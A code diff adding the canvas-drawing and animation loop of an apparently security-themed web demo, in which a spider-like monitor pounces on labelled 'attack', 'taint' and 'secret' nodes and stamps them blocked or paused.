+      ctx.strokeStyle = alertLevel === 'red' ? 'rgba(239, 68, 68, 0.72)' : 'rgba(56, 189, 248, 0.65)';
+      ctx.lineWidth = 2;
+      ctx.setLineDash([6, 5]);
+      ctx.beginPath();
+      ctx.arc(0, 0, 44, 0, Math.PI * 2);
+      ctx.stroke();
+      ctx.restore();
+    }
+
+    const legPairs = [
+      { bx: 8,  by: -10, midX: 25, midY: -28, tipX: 40, tipY: -22, ph: 0.0 },
+      { bx: 3,  by: -12, midX: 14, midY: -34, tipX: 28, tipY: -40, ph: 1.4 },
+      { bx: -4, by: -11, midX: -8, midY: -34, tipX: -22, tipY: -36, ph: 2.8 },
+      { bx: -10, by: -9, midX: -26, midY: -28, tipX: -42, tipY: -20, ph: 4.1 },
+    ];
+    const legColor = alertLevel === 'red' ? '#f87171' : alertLevel === 'orange' ? '#fb923c' : '#7dd3fc';
+    ctx.lineCap = 'round';
+    ctx.lineJoin = 'round';
+    const stride = pouncing ? 7 : (alertLevel === 'yellow' ? 3.2 : 1.8);
+    const freq = pouncing ? 14 : 4.2;
+
+    for (const side of [-1, 1]) {
+      for (const lp of legPairs) {
+        const w = Math.sin(tSec * freq + lp.ph + (side > 0 ? 1.5 : 0)) * stride;
+        const reach = pouncing ? 1.16 : 1.0;
+        ctx.strokeStyle = legColor;
+        ctx.lineWidth = 2.6;
+        ctx.beginPath();
+        ctx.moveTo(lp.bx, lp.by * side);
+        ctx.lineTo(lp.midX * reach + w * 0.5, (lp.midY * reach + w) * side);
+        ctx.lineTo(lp.tipX * reach + w, (lp.tipY * reach + w * 0.6) * side);
+        ctx.stroke();
+      }
+    }
+
+    ctx.fillStyle = '#0f2740';
+    ctx.strokeStyle = alertLevel === 'red' ? '#ef4444' : '#38bdf8';
+    ctx.lineWidth = 1.8;
+    ctx.beginPath();
+    ctx.ellipse(-19, 0, 14, 11, 0, 0, Math.PI * 2);
+    ctx.fill();
+    ctx.stroke();
+
+    ctx.strokeStyle = alertLevel === 'red' ? 'rgba(248,113,113,0.55)' : 'rgba(56,189,248,0.42)';
+    ctx.lineWidth = 1.4;
+    ctx.beginPath();
+    ctx.moveTo(-25, -5); ctx.quadraticCurveTo(-19, 0, -25, 5);
+    ctx.moveTo(-17, -7); ctx.quadraticCurveTo(-11, 0, -17, 7);
+    ctx.stroke();
+
+    ctx.fillStyle = '#133252';
+    ctx.strokeStyle = alertLevel === 'red' ? '#f87171' : alertLevel === 'orange' ? '#fb923c' : '#7dd3fc';
+    ctx.lineWidth = 2;
+    ctx.beginPath();
+    ctx.roundRect(-7, -14, 24, 28, 10);
+    ctx.fill();
+    ctx.stroke();
+
+    const eyeGlow = alertLevel === 'red' ? '#ef4444'
+      : alertLevel === 'orange' ? '#f97316'
+      : alertLevel === 'yellow' ? '#eab308'
+      : '#38bdf8';
+
+    ctx.shadowColor = eyeGlow;
+    ctx.shadowBlur = alertLevel === 'red' ? 14 : 8;
+    ctx.fillStyle = eyeGlow;
+
+    for (const syEye of [-5.2, 5.2]) {
+      ctx.beginPath();
+      ctx.arc(13.5, syEye, 3.8, 0, Math.PI * 2);
+      ctx.fill();
+      ctx.fillStyle = '#ffffff';
+      ctx.beginPath();
+      ctx.arc(14.7, syEye - 0.8, 1.2, 0, Math.PI * 2);
+      ctx.fill();
+      ctx.fillStyle = eyeGlow;
+    }
+    for (const syEye of [-10.8, 10.8]) {
+      ctx.beginPath();
+      ctx.arc(11.0, syEye, 2.1, 0, Math.PI * 2);
+      ctx.fill();
+    }
+    ctx.shadowBlur = 4;
+    for (const syEye of [-11.5, 11.5]) {
+      ctx.beginPath();
+      ctx.arc(4.2, syEye, 1.5, 0, Math.PI * 2);
+      ctx.fill();
+      ctx.beginPath();
+      ctx.arc(-2.2, syEye * 0.92, 1.6, 0, Math.PI * 2);
+      ctx.fill();
+    }
+
+    ctx.restore();
+  }
+
+  function drawNode(x, y, label, kind, snared, tSec) {
+    ctx.save();
+    const color = kind === 'attack' ? '#ef4444'
+      : kind === 'warn' ? '#f97316'
+      : kind === 'taint' ? '#eab308'
+      : kind === 'secret' ? '#38bdf8'
+      : '#22c55e';
+
+    const pulse = 18 + Math.sin(tSec * 6) * 4;
+    ctx.strokeStyle = color;
+    ctx.globalAlpha = 0.35;
+    ctx.lineWidth = 2;
+    ctx.beginPath();
+    ctx.arc(x, y, pulse, 0, Math.PI * 2);
+    ctx.stroke();
+
+    ctx.globalAlpha = 1;
+    ctx.fillStyle = '#07111e';
+    ctx.strokeStyle = color;
+    ctx.lineWidth = 2.4;
+    ctx.beginPath();
+    ctx.arc(x, y, 12, 0, Math.PI * 2);
+    ctx.fill();
+    ctx.stroke();
+
+    ctx.fillStyle = color;
+    ctx.beginPath();
+    ctx.arc(x, y, 5, 0, Math.PI * 2);
+    ctx.fill();
+
+    if (snared) {
+      ctx.strokeStyle = '#fca5a5';
+      ctx.lineWidth = 1.8;
+      for (let i = 0; i < 6; i++) {
+        const a = (i / 6) * Math.PI * 2 + tSec * 0.6;
+        ctx.beginPath();
+        ctx.moveTo(x + Math.cos(a) * 18, y + Math.sin(a) * 18);
+        ctx.lineTo(x + Math.cos(a + 2.2) * 18, y + Math.sin(a + 2.2) * 18);
+        ctx.stroke();
+      }
+    }
+
+    ctx.font = '700 11px ui-monospace, "SF Mono", Menlo, monospace';
+    const tw = ctx.measureText(label).width;
+    const pw = tw + 16;
+    const px = Math.max(12, Math.min(canvas.clientWidth - pw - 12, x - pw / 2));
+    const py = y > canvas.clientHeight * 0.62 ? y + 22 : y - 36;
+    ctx.fillStyle = 'rgba(7, 17, 30, 0.92)';
+    ctx.strokeStyle = color;
+    ctx.lineWidth = 1.2;
+    ctx.beginPath();
+    ctx.roundRect(px, py, pw, 22, 6);
+    ctx.fill();
+    ctx.stroke();
+    ctx.fillStyle = '#f8fafc';
+    ctx.textAlign = 'center';
+    ctx.textBaseline = 'middle';
+    ctx.fillText(label, px + pw / 2, py + 11.5);
+    ctx.restore();
+  }
+
+  function drawFrame(nowMs) {
+    const scn = SCENARIOS[currentKey];
+    const t = nowMs % scn.duration;
+    const tSec = nowMs / 1000;
+    const w = canvas.clientWidth;
+    const h = canvas.clientHeight;
+    const cx = w * 0.50;
+    const cy = h * 0.52;
+
+    let activeIdx = 0;
+    for (let i = 0; i < scn.steps.length; i++) {
+      if (t >= scn.steps[i].at) activeIdx = i;
+    }
+    const step = scn.steps[activeIdx];
+    const stepProgress = clamp01((t - step.at) / Math.max(1, step.end - step.at));
+
+    phaseTagEl.textContent = step.phase;
+    verdictChipEl.textContent = step.badge;
+    verdictChipEl.className = 'verdict-chip' + (step.verdict !== 'green' ? ` ${step.verdict}` : '');
+    arenaStatusEl.textContent = step.status;
+    latencyTagEl.textContent = step.latency;
+    scoreTagEl.textContent = `risk ${step.risk}`;
+
+    setMeter(mEye, mEyeVal, step.meters[0]);
+    setMeter(mBloom, mBloomVal, step.meters[1]);
+    setMeter(mSilk, mSilkVal, step.meters[2]);
+    setMeter(mSnn, mSnnVal, step.meters[3]);
+
+    scn.steps.forEach((s, idx) => {
+      const el = document.getElementById(`step-${idx}`);
+      if (!el) return;
+      el.className = 'step-row'
+        + (idx === activeIdx ? ` active ${s.verdict}` : idx < activeIdx ? ` done ${s.verdict}` : '');
+    });
+
+    ctx.clearRect(0, 0, w, h);
+    drawWeb(w, h, cx, cy, tSec, step.verdict);
+
+    for (let i = decoys.length - 1; i >= 0; i--) {
+      const d = decoys[i];
+      const age = (nowMs - d.born) / 1000;
+      if (age > 2.4) { decoys.splice(i, 1); continue; }
+      ctx.save();
+      ctx.globalAlpha = Math.max(0, 1 - age / 2.4);
+      ctx.strokeStyle = 'rgba(148, 163, 184, 0.5)';
+      ctx.beginPath();
+      ctx.arc(d.x * w, d.y * h, 8 + age * 18, 0, Math.PI * 2);
+      ctx.stroke();
+      ctx.font = '600 10px ui-monospace, monospace';
+      ctx.fillStyle = '#94a3b8';
+      ctx.fillText('LN4: wind ignored', d.x * w + 12, d.y * h - 6);
+      ctx.restore();
+    }
+
+    for (let i = 0; i < activeIdx; i++) {
+      const prev = scn.steps[i].prey;
+      if (prev.kind === 'safe') continue;
+      const px = prev.tx * w;
+      const py = prev.ty * h;
+      ctx.save();
+      ctx.strokeStyle = prev.kind === 'secret' ? 'rgba(56, 189, 248, 0.45)' : 'rgba(234, 179, 8, 0.45)';
+      ctx.lineWidth = 1.6;
+      ctx.setLineDash([5, 4]);
+      ctx.beginPath();
+      ctx.moveTo(cx, cy);
+      ctx.lineTo(px, py);
+      ctx.stroke();
+      ctx.restore();
+      drawNode(px, py, prev.label, prev.kind, false, tSec);
+    }
+
+    const prey = step.prey;
+    const moveT = easeOutCubic(Math.min(1, stepProgress * 1.6));
+    const px = lerp(prey.x, prey.tx, moveT) * w;
+    const py = lerp(prey.y, prey.ty, moveT) * h;
+
+    let sx = cx;
+    let sy = cy;
+    let pouncing = false;
+    let snared = false;
+    if (prey.strikeAt && t >= prey.strikeAt) {
+      const leapT = easeOutCubic((t - prey.strikeAt) / 420);
+      pouncing = leapT < 1;
+      snared = leapT > 0.72;
+      sx = lerp(cx, lerp(cx, px, 0.70), leapT);
+      sy = lerp(cy, lerp(cy, py, 0.70), leapT);
+      ctx.save();
+      ctx.strokeStyle = step.verdict === 'red' ? 'rgba(239, 68, 68, 0.85)' : 'rgba(249, 115, 22, 0.85)';
+      ctx.lineWidth = 2.6;
+      ctx.beginPath();
+      ctx.moveTo(cx, cy);
+      ctx.lineTo(sx, sy);
+      ctx.stroke();
+      ctx.restore();
+    } else if (step.verdict === 'yellow') {
+      sx = lerp(cx, px, 0.14 * moveT);
+      sy = lerp(cy, py, 0.14 * moveT);
+    }
+
+    ctx.save();
+    ctx.strokeStyle = step.verdict === 'red' ? 'rgba(239, 68, 68, 0.75)'
+      : step.verdict === 'orange' ? 'rgba(249, 115, 22, 0.65)'
+      : step.verdict === 'yellow' ? 'rgba(234, 179, 8, 0.55)'
+      : 'rgba(56, 189, 248, 0.28)';
+    ctx.lineWidth = step.verdict === 'red' ? 2.4 : 1.5;
+    ctx.setLineDash(step.verdict === 'red' ? [] : [4, 4]);
+    ctx.beginPath();
+    ctx.moveTo(sx, sy);
+    ctx.lineTo(px, py);
+    ctx.stroke();
+    ctx.restore();
+
+    drawNode(px, py, prey.label, prey.kind, snared, tSec);
+
+    const lookX = (!isGifMode && mouse.active && step.verdict === 'green') ? mouse.x * w : px;
+    const lookY = (!isGifMode && mouse.active && step.verdict === 'green') ? mouse.y * h : py;
+    const angle = Math.atan2(lookY - sy, lookX - sx);
+
+    const bloomActive = step.meters[1] > 40;
+    drawSpider(sx, sy, angle, tSec, step.verdict, bloomActive, pouncing);
+
+    if (snared) {
+      const stampText = step.verdict === 'red' ? 'BLOCKED IN ' + step.latency : 'PAUSED IN ' + step.latency;
+      ctx.save();
+      ctx.font = '800 12.5px ui-monospace, "SF Mono", Menlo, monospace';
+      const sw = ctx.measureText(stampText).width + 26;
+      const bx = cx - sw / 2;
+      const by = 48;
+      ctx.fillStyle = step.verdict === 'red' ? 'rgba(127, 29, 29, 0.94)' : 'rgba(124, 45, 18, 0.94)';
+      ctx.strokeStyle = step.verdict === 'red' ? '#f87171' : '#fb923c';
+      ctx.lineWidth = 2;
+      ctx.beginPath();
+      ctx.roundRect(bx, by, sw, 28, 999);
+      ctx.fill();
+      ctx.stroke();
+      ctx.fillStyle = '#ffffff';
+      ctx.textAlign = 'center';
+      ctx.textBaseline = 'middle';
+      ctx.fillText(stampText, cx, by + 14.5);
+      ctx.restore();
+    }
+  }
+
+  window.__setDemoTime = (ms) => {
+    manualTime = ms;
+    drawFrame(ms);
+  };
+
+  setScenario(params.get('scn') || 'exfil');
+
+  function loop(now) {
+    if (manualTime === null) {
+      const dt = Math.min(80, now - lastWall);
+      lastWall = now;
+      elapsed += dt;
+      drawFrame(elapsed);
+    }
+    requestAnimationFrame(loop);
+  }
+  requestAnimationFrame(loop);
+})();
+</script>
+</body>
+</html>
